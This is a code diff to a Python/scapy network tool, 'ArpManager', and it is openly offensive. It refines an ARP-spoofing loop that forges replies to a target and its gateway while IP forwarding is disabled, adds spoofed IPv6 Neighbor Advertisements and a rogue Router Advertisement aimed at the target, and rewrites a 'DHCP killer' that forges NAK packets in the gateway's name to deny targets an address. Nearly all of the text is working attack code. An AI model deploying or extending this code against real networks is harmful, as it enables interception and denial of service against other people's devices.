@@ -272,15 +272,26 @@ class ArpManager:
 
     def _spoof_loop(self, ip, mac):
         self._toggle_ip_forwarding(enable=False)
-        bogus_mac = "08:00:27:00:00:00"
         
-        pkt_target = Ether(dst=mac)/ARP(op=2, pdst=ip, hwdst=mac, psrc=self.gateway_ip, hwsrc=bogus_mac)
-        pkt_gateway = Ether(dst=self.gateway_mac)/ARP(op=2, pdst=self.gateway_ip, hwdst=self.gateway_mac, psrc=ip, hwsrc=bogus_mac)
+        # Use real MAC address from interface to avoid crashes
+        real_mac = conf.mac
+        
+        pkt_target = Ether(dst=mac)/ARP(op=2, pdst=ip, hwdst=mac, psrc=self.gateway_ip, hwsrc=real_mac)
+        pkt_gateway = Ether(dst=self.gateway_mac)/ARP(op=2, pdst=self.gateway_ip, hwdst=self.gateway_mac, psrc=ip, hwsrc=real_mac)
+        
+        # IPv6 Neighbor Discovery using real MAC
+        ipv6_gw = "fe80::1"
+        pkt_v6_na = IPv6(dst="ff02::1")/ICMPv6ND_NA(tgt=ipv6_gw, R=1, S=1, O=1)/ICMPv6NDOptDstLLAddr(lladdr=real_mac)
+        
+        # RA Attack: IPv6 Router Advertisement using real MAC
+        pkt_v6_ra = IPv6(dst=mac)/ICMPv6ND_RA(chlim=255, M=0, O=0, routerlifetime=1800, prf='High')/ICMPv6NDOptDstLLAddr(lladdr=real_mac)
         
         while self.active_targets.get(ip, {}).get("running", False):
             try:
                 sendp(pkt_target, verbose=False)
                 sendp(pkt_gateway, verbose=False)
+                sendp(pkt_v6_na, verbose=False)
+                sendp(pkt_v6_ra, verbose=False) # The IPv6 Router Advertisement
                 time.sleep(0.7)
             except:
                 break
@@ -300,20 +311,18 @@ class ArpManager:
         sniff(filter="udp port 53", prn=process_dns, store=0)
 
     def _dhcp_killer(self):
-        """Blocks new devices from getting IP addresses"""
+        """Blocks target devices from obtaining IP addresses via DHCP NAK"""
         def process_dhcp(pkt):
-            if pkt.haslayer(DHCP):
-                msg_type = [x[1] for x in pkt[DHCP].options if x[0] == 'message-type'][0]
-                if msg_type in [1, 3]: # DISCOVER or REQUEST
-                    target_mac = pkt[Ether].src
-            # Block target devices by sending NAK only if target is active
+            if not pkt.haslayer(DHCP): return
+            msg_type = [x[1] for x in pkt[DHCP].options if x[0] == 'message-type'][0]
+            if msg_type not in [1, 3]: return # Only DISCOVER or REQUEST
+            target_mac = pkt[Ether].src
+            # Block target devices by sending NAK (reject their IP request)
             if any(tmac == target_mac for tmac in self.active_targets):
-                    # Send NAK (Negative Acknowledgment)
-                    # This tells the device its requested IP is rejected
-                    nak = Ether(dst=target_mac)/IP(src=self.gateway_ip, dst="255.255.255.255")/\
-                          UDP(sport=67, dport=68)/BOOTP(op=2, yiaddr="0.0.0.0", siaddr="0.0.0.0", chaddr=pkt[BOOTP].chaddr)/\
-                          DHCP(options=[("message-type", "nak"), ("server_id", self.gateway_ip), "end"])
-                    sendp(nak, verbose=False)
+                nak = Ether(dst=target_mac)/IP(src=self.gateway_ip, dst="255.255.255.255")/\
+                      UDP(sport=67, dport=68)/BOOTP(op=2, yiaddr="0.0.0.0", siaddr="0.0.0.0", chaddr=pkt[BOOTP].chaddr)/\
+                      DHCP(options=[("message-type", "nak"), ("server_id", self.gateway_ip), "end"])
+                sendp(nak, verbose=False)
 
         sniff(filter="udp port 67 or 68", prn=process_dhcp, store=0)
 
